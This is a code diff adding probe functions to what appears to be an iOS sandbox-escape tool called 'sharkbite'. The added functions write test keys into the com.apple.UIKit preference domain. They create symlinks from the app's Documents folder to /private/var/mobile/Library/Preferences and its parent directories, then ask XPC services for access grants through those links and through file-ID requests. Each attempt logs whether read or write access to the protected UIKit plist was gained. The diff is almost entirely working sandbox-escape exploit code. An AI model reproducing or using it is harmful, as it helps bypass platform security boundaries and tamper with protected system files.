@@ -3,6 +3,7 @@
 #import "worse_query.h"
 
 #import <Foundation/Foundation.h>
+#import <CoreFoundation/CoreFoundation.h>
 #import <dlfcn.h>
 #import <xpc/xpc.h>
 #include <errno.h>
@@ -295,4 +296,179 @@ NSDictionary *sharkbiteProbeMCMVariants(void) {
     SBLog(@"MCM probe %@", summary);
     dlclose(mgr);
     return @{ @"ok": @(successCount > 0), @"lines": lines };
+}
+
+
+// MARK: - direct CFPreferences access
+
+NSDictionary *sharkbiteProbeDirectPrefs(void) {
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    NSString *domain = @"com.apple.UIKit";
+    NSString *key = @"UIAnimationDragCoefficient";
+    NSString *file = @"/private/var/mobile/Library/Preferences/com.apple.UIKit.plist";
+
+    // current effective value (merges managed profile + user prefs)
+    CFTypeRef cur = CFPreferencesCopyAppValue((__bridge CFStringRef)key, (__bridge CFStringRef)domain);
+    NSString *curDesc = @"(nil)";
+    if (cur) {
+        if (CFGetTypeID(cur) == CFNumberGetTypeID()) curDesc = [NSString stringWithFormat:@"%.3f", [(__bridge NSNumber *)cur doubleValue]];
+        else curDesc = [(__bridge id)cur description];
+        CFRelease(cur);
+    }
+    [lines addObject:[NSString stringWithFormat:@"effective %@ = %@", key, curDesc]];
+    SBLog(@"prefs effective %@ = %@", key, curDesc);
+
+    int e = 0;
+    BOOL dirOpen = SBCanOpenDir([file stringByDeletingLastPathComponent], &e);
+    struct stat st;
+    BOOL fileStat = lstat(file.fileSystemRepresentation, &st) == 0;
+    NSData *direct = [NSData dataWithContentsOfFile:file];
+    NSString *fileLine = [NSString stringWithFormat:@"direct: Preferences %@, file stat=%d read=%luB R=%d W=%d",
+                          dirOpen ? @"OPEN" : [NSString stringWithFormat:@"DENIED(errno %d)", e],
+                          fileStat, (unsigned long)direct.length,
+                          access(file.fileSystemRepresentation, R_OK) == 0,
+                          access(file.fileSystemRepresentation, W_OK) == 0];
+    [lines addObject:fileLine];
+    SBLog(@"%@", fileLine);
+
+    // Test writing a harmless probe key through cfprefsd.
+    NSString *probeKey = @"SharkBiteProbe";
+    CFPreferencesSetValue((__bridge CFStringRef)probeKey, kCFBooleanTrue,
+                          (__bridge CFStringRef)domain, kCFPreferencesCurrentUser, kCFPreferencesAnyHost);
+    BOOL sync = CFPreferencesSynchronize((__bridge CFStringRef)domain, kCFPreferencesCurrentUser, kCFPreferencesAnyHost);
+    CFTypeRef back = CFPreferencesCopyAppValue((__bridge CFStringRef)probeKey, (__bridge CFStringRef)domain);
+    BOOL writeOK = back != NULL;
+    if (back) CFRelease(back);
+    // remove probe key
+    CFPreferencesSetValue((__bridge CFStringRef)probeKey, NULL,
+                          (__bridge CFStringRef)domain, kCFPreferencesCurrentUser, kCFPreferencesAnyHost);
+    CFPreferencesSynchronize((__bridge CFStringRef)domain, kCFPreferencesCurrentUser, kCFPreferencesAnyHost);
+    NSString *cfLine = [NSString stringWithFormat:@"CFPreferences write %@: sync=%d readback=%d", domain, sync, writeOK];
+    [lines addObject:cfLine];
+    SBLog(@"%@", cfLine);
+
+    // NSUserDefaults suite variant
+    NSUserDefaults *ud = [[NSUserDefaults alloc] initWithSuiteName:domain];
+    [ud setBool:YES forKey:probeKey];
+    BOOL udSync = [ud synchronize];
+    BOOL udBack = [ud boolForKey:probeKey];
+    [ud removeObjectForKey:probeKey];
+    [ud synchronize];
+    NSString *udLine = [NSString stringWithFormat:@"NSUserDefaults suite write: sync=%d readback=%d", udSync, udBack];
+    [lines addObject:udLine];
+    SBLog(@"%@", udLine);
+
+    return @{ @"ok": @(writeOK || udBack), @"lines": lines };
+}
+
+// MARK: - symlink traversal
+
+static NSString *SBSymlinkPath(NSString *targetDir) {
+    NSArray<NSString *> *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
+    if (!docs.count) return nil;
+    return [docs.firstObject stringByAppendingPathComponent:@"SharkBitePrefsLink"];
+}
+
+BOOL sharkbiteTrySymlinkGrant(NSString *targetDir, NSString **outMethod) {
+    NSString *link = SBSymlinkPath(targetDir);
+    if (!link.length) return NO;
+    NSFileManager *fm = NSFileManager.defaultManager;
+    struct stat st;
+    if (lstat(link.fileSystemRepresentation, &st) == 0) {
+        if (S_ISLNK(st.st_mode)) unlink(link.fileSystemRepresentation);
+        else [fm removeItemAtPath:link error:NULL];
+    }
+    if (symlink(targetDir.fileSystemRepresentation, link.fileSystemRepresentation) != 0) {
+        SBLog(@"symlink grant: symlink failed errno=%d", errno);
+        return NO;
+    }
+    NSDictionary *r = hd_photos_grant(link) ?: @{};
+    BOOL ok = [r[@"ok"] boolValue];
+    int e = 0;
+    BOOL dirOpen = SBCanOpenDir(targetDir, &e);
+    BOOL wOK = access(targetDir.fileSystemRepresentation, W_OK) == 0;
+    SBLog(@"symlink grant %@ -> ok=%d token=%@ | target %@ open=%d(err=%d) W_OK=%d err=%@",
+          link, ok, r[@"tokenClass"] ?: @"none", targetDir, dirOpen, e, wOK, r[@"error"] ?: @"");
+    if (ok && (dirOpen || wOK)) {
+        if (outMethod) *outMethod = @"hotd0g/symlink";
+        return YES;
+    }
+    return NO;
+}
+
+NSDictionary *sharkbiteProbeSymlink(void) {
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    NSString *targetDir = @"/private/var/mobile/Library/Preferences";
+    NSString *targetFile = [targetDir stringByAppendingPathComponent:@"com.apple.UIKit.plist"];
+    NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject ?: @"?";
+    [lines addObject:[NSString stringWithFormat:@"home: %@", NSHomeDirectory()]];
+    [lines addObject:[NSString stringWithFormat:@"docs: %@", docs]];
+    SBLog(@"symlink probe home=%@ docs=%@", NSHomeDirectory(), docs);
+
+    NSArray<NSString *> *dirs = @[@"/private/var/mobile/Library/Preferences",
+                                  @"/private/var/mobile/Library",
+                                  @"/private/var/mobile",
+                                  @"/private/var"];
+    for (NSString *dir in dirs) {
+        BOOL ok = sharkbiteTrySymlinkGrant(dir, NULL);
+        int e = 0;
+        BOOL open = SBCanOpenDir(dir, &e);
+        BOOL r = access(targetFile.fileSystemRepresentation, R_OK) == 0;
+        BOOL w = access(targetFile.fileSystemRepresentation, W_OK) == 0;
+        NSString *line = [NSString stringWithFormat:@"link->%@: granted=%d | open=%d(%d) fileR=%d fileW=%d", dir, ok, open, e, r, w];
+        [lines addObject:line];
+        SBLog(@"%@", line);
+        if (open || r || w) break;
+    }
+    // Also symlink directly to the plist file and try to grant it.
+    NSString *linkFile = [docs stringByAppendingPathComponent:@"SharkBiteUKitLink.plist"];
+    unlink(linkFile.fileSystemRepresentation);
+    if (symlink(targetFile.fileSystemRepresentation, linkFile.fileSystemRepresentation) == 0) {
+        NSDictionary *r = hd_photos_grant(linkFile) ?: @{};
+        NSData *d = [NSData dataWithContentsOfFile:targetFile];
+        BOOL canRead = d.length > 0;
+        BOOL canWrite = access(targetFile.fileSystemRepresentation, W_OK) == 0;
+        NSString *line = [NSString stringWithFormat:@"file symlink grant: ok=%d token=%@ read=%luB W=%d err=%@",
+                          [r[@"ok"] boolValue], r[@"tokenClass"] ?: @"none",
+                          (unsigned long)d.length, canWrite, r[@"error"] ?: @""];
+        [lines addObject:line];
+        SBLog(@"%@", line);
+    } else {
+        [lines addObject:[NSString stringWithFormat:@"file symlink failed errno=%d", errno]];
+    }
+    BOOL any = (access(targetDir.fileSystemRepresentation, W_OK) == 0) ||
+               (access(targetFile.fileSystemRepresentation, W_OK) == 0);
+    return @{ @"ok": @(any), @"lines": lines };
+}
+
+// MARK: - LocalStorage fid parent grants
+
+NSDictionary *sharkbiteProbeFIDParent(void) {
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    NSDictionary *conn = hd_connect() ?: @{};
+    if (![conn[@"ok"] boolValue]) {
+        [lines addObject:@"XPC connect failed"];
+        return @{ @"ok": @NO, @"lines": lines };
+    }
+    NSString *targetDir = @"/private/var/mobile/Library/Preferences";
+    NSString *targetFile = [targetDir stringByAppendingPathComponent:@"com.apple.UIKit.plist"];
+    NSArray<NSString *> *paths = @[@"/private/var/mobile/Library",
+                                   @"/private/var/mobile",
+                                   @"/private/var/mobile/Library/Preferences"];
+    for (NSString *p in paths) {
+        SBLog(@"FID grant try %@", p);
+        NSDictionary *r = hd_fid_grant(p) ?: @{};
+        BOOL ok = [r[@"ok"] boolValue];
+        int e = 0;
+        BOOL open = SBCanOpenDir(targetDir, &e);
+        BOOL w = access(targetFile.fileSystemRepresentation, W_OK) == 0;
+        BOOL rd = access(targetFile.fileSystemRepresentation, R_OK) == 0;
+        NSString *line = [NSString stringWithFormat:@"fid %@: ok=%@ err=%@ | Prefs open=%d(%d) R=%d W=%d",
+                          p, ok ? @"YES" : @"NO", r[@"error"] ?: r[@"detail"] ?: @"",
+                          open, e, rd, w];
+        [lines addObject:line];
+        SBLog(@"%@", line);
+        if (open || w) return @{ @"ok": @YES, @"lines": lines };
+    }
+    return @{ @"ok": @NO, @"lines": lines };
 }
